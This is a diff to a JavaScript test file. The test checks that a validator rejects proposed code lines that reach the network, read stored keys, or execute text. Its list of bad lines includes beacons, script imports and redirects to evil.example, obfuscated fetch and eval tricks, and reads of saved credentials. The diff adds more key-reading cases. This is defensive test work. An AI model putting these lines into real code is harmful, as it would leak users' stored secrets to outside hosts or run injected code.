@@ -103,7 +103,7 @@ test('too big, no new check, or a changed check is not a fix', () => {
 });
 
 test('a line that reaches out, reads what the phone keeps or runs text as code is not a fix, however it is dressed', () => {
-  const bad = ["fetch('/x')", 'const f = fetch; f(u)', 'fetch?.(u)', 'const u = "https://evil.example"', 'eval(t)', "localStorage.getItem('ride-coach:claude')", "window['fe' + 'tch'](u)", "new Image().src = '//evil.example/?'", "import '//evil.example/x.js'", "import { execSync } from 'node:child_process';", "location.href = '//evil.example'",
+  const bad = ["fetch('/x')", 'const f = fetch; f(u)', 'fetch?.(u)', 'const u = "https://evil.example"', 'eval(t)', "localStorage.getItem('ride-coach:claude')", 'phone.getItem(K.claude)', 'const k = K.icu;', "import { phone } from './saved.js';", "window['fe' + 'tch'](u)", "new Image().src = '//evil.example/?'", "import '//evil.example/x.js'", "import { execSync } from 'node:child_process';", "location.href = '//evil.example'",
     "open('//evil.example')", '<script src=//evil.example/x.js></script>', "@import '//evil.example/x.css';", 'background: url(//evil.example/x)', '<img src="//evil.example/x">', '<b onclick="x()">', '<META http-equiv="refresh">', "[].map.constructor('x')()"];
   for (const l of bad) assert.match(problems([f(D, 1, 0, { patch: `+${l}` }), T]).join(), /reaches out/, l);
   for (const l of ['function draw(image) { return image; }', "import { ring } from './ring.js';", 'const top = 4; // from the owner', '<p class="big">Open the map</p>', 'font-size: 2rem;']) assert.deepEqual(problems([f(D, 1, 0, { patch: `+${l}` }), T]), [], l);
